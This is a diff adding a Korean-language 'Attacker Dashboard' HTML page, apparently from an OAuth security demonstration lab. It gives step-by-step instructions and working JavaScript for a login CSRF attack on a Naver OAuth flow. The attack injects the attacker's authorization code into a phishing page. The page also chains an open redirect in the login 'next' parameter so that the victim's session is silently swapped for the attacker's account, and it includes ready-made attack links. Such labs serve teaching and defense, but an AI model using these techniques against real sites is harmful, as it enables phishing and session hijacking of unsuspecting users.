@@ -1,0 +1,72 @@
+<!DOCTYPE html>
+<html lang="ko">
+<head><meta charset="UTF-8"><title>Attacker Dashboard</title></head>
+<body>
+<h1>Attacker Dashboard</h1>
+<hr>
+
+<h2>공격 1: CSRF (State 미검증) — 피싱 사이트 연동</h2>
+<p>
+  <b>목표:</b> 공격자의 OAuth code를 피싱 사이트에 실시간 주입 →
+  피해자가 가짜 로그인 버튼을 누르면 공격자 계정으로 강제 로그인됨
+</p>
+<ol>
+  <li>공격자가 <code>{{ victim_url }}/login</code> 으로 OAuth 플로우를 시작한다.</li>
+  <li>네이버 로그인 후 받은 <b>code</b> 값을 복사한다 (callback URL은 방문하지 않음).</li>
+  <li>아래 입력창에 code를 붙여넣고 <b>피싱 사이트에 적용</b>을 클릭한다.</li>
+  <li>피해자에게 피싱 링크를 전송 → 피해자가 버튼 클릭 시 자동으로 공격자 계정으로 로그인됨.</li>
+</ol>
+
+<div>
+  <label>주입할 OAuth code:
+    <input id="code-input" size="60" placeholder="네이버에서 받은 code 값">
+  </label>
+  <button onclick="applyCode()">피싱 사이트에 적용</button>
+  <span id="set-status" style="margin-left:10px;color:green;"></span>
+</div>
+
+<p>
+  CSRF 자동 공격 (페이지 열기만 해도 즉시 실행):
+  <a href="{{ attacker_url }}/csrf-auto" target="_blank">{{ attacker_url }}/csrf-auto</a>
+</p>
+
+<script>
+function applyCode() {
+  const code = document.getElementById('code-input').value.trim();
+  const status = document.getElementById('set-status');
+  if (!code) { status.style.color='red'; status.textContent='code를 입력하세요.'; return; }
+  fetch('/set-code', {
+    method: 'POST',
+    headers: {'Content-Type': 'application/json'},
+    body: JSON.stringify({code: code})
+  })
+  .then(r => r.json())
+  .then(data => {
+    if (data.ok) {
+      status.style.color = 'green';
+      status.textContent = '피싱 사이트에 적용 완료!';
+    }
+  })
+  .catch(() => { status.style.color='red'; status.textContent='오류 발생'; });
+}
+</script>
+
+<hr>
+<h2>공격 1-B: Open Redirect + CSRF 체이닝</h2>
+<p>
+  <b>목표:</b> 피해자가 victim 도메인 링크를 믿고 자기 계정으로 정상 로그인 →
+  로그인 직후 자동으로 공격자 계정으로 세션 교체됨
+</p>
+<ol>
+  <li>위에서 code를 먼저 적용해둔다.</li>
+  <li>피해자에게 아래 링크 전송 — URL이 <code>{{ victim_url }}</code> 로 시작하므로 신뢰함.</li>
+  <li>피해자가 네이버 로그인 완료 → <code>/csrf-auto</code> 로 리다이렉트 → 즉시 자동 제출.</li>
+  <li>피해자 세션이 공격자 계정으로 교체됨. 피해자는 아무것도 눈치채지 못함.</li>
+</ol>
+<code>{{ victim_url }}/login?next={{ attacker_url }}/csrf-auto</code>
+<br><br>
+<a href="{{ victim_url }}/login?next={{ attacker_url }}/csrf-auto"
+   target="_blank">체이닝 공격 링크 직접 테스트</a>
+
+</body>
+</html>
